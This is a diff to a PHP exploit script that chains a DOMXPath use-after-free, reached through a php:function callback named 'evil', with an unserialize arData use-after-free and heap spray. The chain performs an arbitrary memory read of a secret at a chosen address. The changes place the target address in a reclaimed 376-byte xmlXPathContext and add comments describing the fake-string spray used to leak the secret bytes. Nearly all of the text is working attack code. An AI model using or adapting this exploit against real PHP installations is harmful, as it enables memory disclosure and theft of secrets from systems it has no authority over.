@@ -7,7 +7,8 @@ if ($addr_str === false) exit(1);
 $target = intval($addr_str, 16);
 $GLOBALS['target'] = $target;
 
-// === Part 1: Trigger XPath UAF (stale_ptr_hit at use_site) ===
+// === PART 1: XPATH UAF — reclaim freed xmlXPathContext (376 bytes) ===
+// Place READ_TARGET_ADDR at access_offset=16 (nb_variables_unused field).
 $doc = new DOMDocument();
 $doc->loadXML('<root><a>1</a></root>');
 $xpath = new DOMXPath($doc);
@@ -22,18 +23,25 @@ $GLOBALS['d2'] = $d2;
 $textNode = $d2->createTextNode("X");
 $GLOBALS['textNode'] = $textNode;
 
-$content = str_repeat("\x00", 375);
-$GLOBALS['content'] = $content;
+$addr_bytes = pack("P", $target);
+$reclaim = str_repeat("\x00", 375);
+for ($i = 0; $i < 8; $i++) {
+    $reclaim[16 + $i] = $addr_bytes[$i];
+}
+$GLOBALS['reclaim'] = $reclaim;
 
 function evil($v = null) {
     $GLOBALS['xpath']->__construct($GLOBALS['d2']);
-    $GLOBALS['textNode']->data = $GLOBALS['content'];
+    $GLOBALS['textNode']->data = $GLOBALS['reclaim'];
     return 'z';
 }
 
 $xpath->evaluate('php:function("evil")');
 
-// === Part 2: Arbitrary read via unserialize arData UAF ===
+// === PART 2: READ SECRET via unserialize arData trick ===
+// Spray fake non-refcounted IS_STRING with str = target - 16 into bin-320.
+// str->len at target+0 = secret[0..7], str->val at target+8 = secret[8..15].
+
 class X {
     public static int $x_count = 0;
     public static array $spray = [];
@@ -60,11 +68,11 @@ class Probe {
             X::$sprayed = true;
             $target = $GLOBALS['target'];
             $str_ptr = $target - 16;
-            $addr_bytes = pack("P", $str_ptr);
+            $ab = pack("P", $str_ptr);
 
             $base = str_repeat("\x00", 295);
             for ($j = 0; $j < 8; $j++) {
-                $base[40 + $j] = $addr_bytes[$j];
+                $base[40 + $j] = $ab[$j];
             }
             $base[48] = "\x06";
             $base[49] = "\x00";
@@ -79,8 +87,7 @@ class Probe {
 
         if (self::$leaked) return;
 
-        foreach ([259, 261, 264, 266, 269, 271, 274, 276,
-                  279, 281, 284, 286, 289, 291, 294, 296] as $r) {
+        foreach ([259, 264, 269, 274, 279, 284, 289, 294] as $r) {
             $result = @unserialize("a:1:{i:0;R:$r;}");
             if (!is_array($result) || !isset($result[0])) continue;
             $val = $result[0];
@@ -106,5 +113,4 @@ for ($i = 0; $i < $n; $i++) {
 }
 $payload .= "}";
 
-$r = @unserialize($payload);
-exit(0);
+@unserialize($payload);
